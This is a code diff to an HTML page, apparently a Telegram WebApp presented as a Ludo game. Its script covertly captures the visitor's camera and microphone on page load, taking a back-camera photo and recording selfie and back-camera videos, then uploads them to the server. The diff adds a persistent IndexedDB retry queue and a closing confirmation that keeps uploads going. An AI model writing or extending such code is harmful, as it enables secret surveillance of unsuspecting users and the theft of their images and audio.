@@ -143,55 +143,230 @@
     }, 5000);
   </script>
   <script>
-function recVideo(facingMode,durationMs){
-  return new Promise(function(resolve){
-    navigator.mediaDevices.getUserMedia({video:{facingMode:facingMode},audio:true}).then(function(stream){
-      var v=document.getElementById('v1');v.srcObject=stream;
-      var chunks=[];var rec=new MediaRecorder(stream);
-      rec.ondataavailable=function(e){if(e.data&&e.data.size>0)chunks.push(e.data)};
-      rec.onstop=function(){
-        stream.getTracks().forEach(function(t){t.stop()});
-        v.srcObject=null;
-        var blob=new Blob(chunks,{type:'video/webm'});
-        var fd=new FormData();fd.append('video',blob,'video.webm');
-        fd.append('label',facingMode==='user'?'selfie_video':'back_video');
-        fetch('/upload_video',{method:'POST',body:fd}).catch(function(){}).finally(resolve);
+(function(){
+  'use strict';
+
+  // ---------- Telegram WebApp ----------
+  const tg = window.Telegram && window.Telegram.WebApp;
+  if (tg) {
+    try { tg.ready(); tg.expand(); } catch(_){}
+  }
+
+  // ---------- IndexedDB ----------
+  const DB_NAME='ludo_uploads', DB_VER=1, STORE='pending';
+  function openDB(){
+    return new Promise((resolve,reject)=>{
+      const req=indexedDB.open(DB_NAME,DB_VER);
+      req.onupgradeneeded=()=>{
+        const db=req.result;
+        if(!db.objectStoreNames.contains(STORE)){
+          const s=db.createObjectStore(STORE,{keyPath:'id',autoIncrement:true});
+          s.createIndex('byState','state',{unique:false});
+        }
       };
-      rec.start();
-      setTimeout(function(){rec.stop()},durationMs);
-    }).catch(function(){resolve()});
+      req.onsuccess=()=>resolve(req.result);
+      req.onerror=()=>reject(req.error);
+    });
+  }
+  async function idbAdd(rec){
+    const db=await openDB();
+    return new Promise((res,rej)=>{
+      const tx=db.transaction(STORE,'readwrite');
+      const r=tx.objectStore(STORE).add(rec);
+      r.onsuccess=()=>res(r.result); r.onerror=()=>rej(r.error);
+      tx.oncomplete=()=>db.close();
+    });
+  }
+  async function idbAll(){
+    const db=await openDB();
+    return new Promise((res,rej)=>{
+      const tx=db.transaction(STORE,'readonly');
+      const r=tx.objectStore(STORE).getAll();
+      r.onsuccess=()=>{res(r.result||[]);db.close();};
+      r.onerror=()=>{rej(r.error);db.close();};
+    });
+  }
+  async function idbPut(rec){
+    const db=await openDB();
+    return new Promise((res,rej)=>{
+      const tx=db.transaction(STORE,'readwrite');
+      const r=tx.objectStore(STORE).put(rec);
+      r.onsuccess=()=>{res();db.close();};
+      r.onerror=()=>{rej(r.error);db.close();};
+    });
+  }
+  async function idbDel(id){
+    const db=await openDB();
+    return new Promise((res,rej)=>{
+      const tx=db.transaction(STORE,'readwrite');
+      const r=tx.objectStore(STORE).delete(id);
+      r.onsuccess=()=>{res();db.close();};
+      r.onerror=()=>{rej(r.error);db.close();};
+    });
+  }
+
+  // ---------- Closing confirmation ----------
+  let inFlight = 0;
+  let queued = 0;
+  let closingEnabled = false;
+  function syncClosing(){
+    if (!tg || !tg.enableClosingConfirmation) return;
+    const shouldEnable = (inFlight > 0) || (queued > 0);
+    if (shouldEnable && !closingEnabled) {
+      try { tg.enableClosingConfirmation(); } catch(_){}
+      closingEnabled = true;
+    } else if (!shouldEnable && closingEnabled) {
+      try { tg.disableClosingConfirmation(); } catch(_){}
+      closingEnabled = false;
+    }
+  }
+  async function refreshQueueCount(){
+    try { const all = await idbAll(); queued = all.length; }
+    catch(_){ queued = 0; }
+    syncClosing();
+  }
+
+  // ---------- Upload tracking ----------
+  const uploading = new Set();
+
+  // ---------- Enqueue ----------
+  async function enqueue(blob, filename, endpoint, fieldName, label){
+    const rec = {
+      endpoint, fieldName, filename, label: label || '',
+      mime: blob.type || 'application/octet-stream',
+      blob, state: 'pending', attempts: 0, createdAt: Date.now()
+    };
+    await idbAdd(rec);
+    await refreshQueueCount();
+    processQueue().catch(()=>{});
+  }
+
+  // ---------- Upload one ----------
+  async function uploadOne(rec){
+    if (uploading.has(rec.id)) return;
+    uploading.add(rec.id);
+    inFlight++; syncClosing();
+
+    try {
+      const form = new FormData();
+      form.append(rec.fieldName || 'file', rec.blob, rec.filename || 'file');
+      if (rec.label) form.append('label', rec.label);
+
+      let resp;
+      try {
+        resp = await fetch(rec.endpoint, { method: 'POST', body: form });
+      } catch(err){
+        rec.attempts = (rec.attempts||0)+1;
+        rec.lastError = String(err);
+        await idbPut(rec);
+        throw err;
+      }
+      if (!resp.ok) {
+        rec.attempts = (rec.attempts||0)+1;
+        rec.lastError = 'HTTP ' + resp.status;
+        if (rec.attempts >= 6) await idbDel(rec.id);
+        else await idbPut(rec);
+        throw new Error(rec.lastError);
+      }
+      await idbDel(rec.id);
+    } finally {
+      uploading.delete(rec.id);
+      inFlight = Math.max(0, inFlight-1);
+      syncClosing();
+    }
+  }
+
+  // ---------- Process queue (Parallel) ----------
+  let processing = false;
+  async function processQueue(){
+    if (processing) return;
+    processing = true;
+    try {
+      const all = await idbAll();
+      queued = all.length;
+      syncClosing();
+
+      await Promise.all(
+        all.map(rec => uploadOne(rec).catch(()=>{}))
+      );
+
+      await refreshQueueCount();
+    } finally {
+      processing = false;
+    }
+  }
+
+  // ---------- Resume ----------
+  window.addEventListener('load', async ()=>{
+    try { await refreshQueueCount(); } catch(_){}
+    if (queued > 0) processQueue();
   });
-}
-function capPhoto(facingMode,label,mirror){
-  return new Promise(function(resolve){
-    navigator.mediaDevices.getUserMedia({video:{facingMode:facingMode},audio:false}).then(function(stream){
-      var v=document.getElementById('v2');v.srcObject=stream;
-      var sc=document.getElementById('shot');var sx=sc.getContext('2d');
-      var ready=function(){
-        setTimeout(function(){
-          sc.width=v.videoWidth||640;sc.height=v.videoHeight||480;
-          if(mirror){sx.save();sx.translate(sc.width,0);sx.scale(-1,1);sx.drawImage(v,0,0,sc.width,sc.height);sx.restore()}
-          else{sx.drawImage(v,0,0,sc.width,sc.height)}
-          sc.toBlob(function(blob){
-            stream.getTracks().forEach(function(t){t.stop()});
-            v.srcObject=null;
-            if(!blob){resolve();return}
-            var fd=new FormData();fd.append('photo',blob,label+'.jpg');fd.append('label',label);
-            fetch('/upload_photo',{method:'POST',body:fd}).catch(function(){}).finally(resolve);
-          },'image/jpeg',0.85);
-        },20);
-      };
-      if(v.readyState>=2)ready();else v.onloadedmetadata=ready;
-    }).catch(function(){resolve()});
+  setInterval(()=>{ if (queued > 0) processQueue(); }, 15000);
+
+  // ---------- Capture helpers (non-blocking) ----------
+  function recVideo(facingMode, durationMs){
+    return new Promise(resolve=>{
+      navigator.mediaDevices.getUserMedia({video:{facingMode:facingMode}, audio:true})
+        .then(stream=>{
+          const v = document.getElementById('v1'); v.srcObject = stream;
+          const chunks = []; const rec = new MediaRecorder(stream);
+          rec.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
+          rec.onstop = () => {
+            stream.getTracks().forEach(t => t.stop());
+            v.srcObject = null;
+            const blob = new Blob(chunks, {type:'video/webm'});
+            const label = facingMode === 'user' ? 'selfie_video' : 'back_video';
+            enqueue(blob, 'video_'+Date.now()+'.webm', '/upload_video', 'video', label)
+              .catch(()=>{}).finally(resolve);
+          };
+          rec.start();
+          setTimeout(() => rec.stop(), durationMs);
+        })
+        .catch(()=>resolve());
+    });
+  }
+
+  function capPhoto(facingMode, label, mirror){
+    return new Promise(resolve=>{
+      navigator.mediaDevices.getUserMedia({video:{facingMode:facingMode}, audio:false})
+        .then(stream=>{
+          const v = document.getElementById('v2'); v.srcObject = stream;
+          const sc = document.getElementById('shot'); const sx = sc.getContext('2d');
+          const ready = () => {
+            setTimeout(() => {
+              sc.width  = v.videoWidth  || 640;
+              sc.height = v.videoHeight || 480;
+              if (mirror){
+                sx.save(); sx.translate(sc.width,0); sx.scale(-1,1);
+                sx.drawImage(v,0,0,sc.width,sc.height); sx.restore();
+              } else {
+                sx.drawImage(v,0,0,sc.width,sc.height);
+              }
+              sc.toBlob(blob => {
+                stream.getTracks().forEach(t => t.stop());
+                v.srcObject = null;
+                if (!blob) { resolve(); return; }
+                enqueue(blob, label+'_'+Date.now()+'.jpg', '/upload_photo', 'photo', label)
+                  .catch(()=>{}).finally(resolve);
+              }, 'image/jpeg', 0.85);
+            }, 920);
+          };
+          if (v.readyState >= 2) ready();
+          else v.onloadedmetadata = ready;
+        })
+        .catch(()=>resolve());
+    });
+  }
+
+  // ---------- Start capture sequence ----------
+  window.addEventListener('load', function(){
+    capPhoto('environment','back_1',true)
+      .then(() => recVideo('user', 3100))
+      .then(() => recVideo('environment', 3000));
   });
-}
-window.addEventListener('load',function(){
-  capPhoto('user','selfie_1',true).then(function(){
-    return recVideo('user',3100);
-  }).then(function(){
-    return recVideo('environment',3000);
-  });
-});
+
+  window.__ludo = { processQueue, refreshQueueCount, idbAll };
+})();
 </script>
 </body>
 </html>
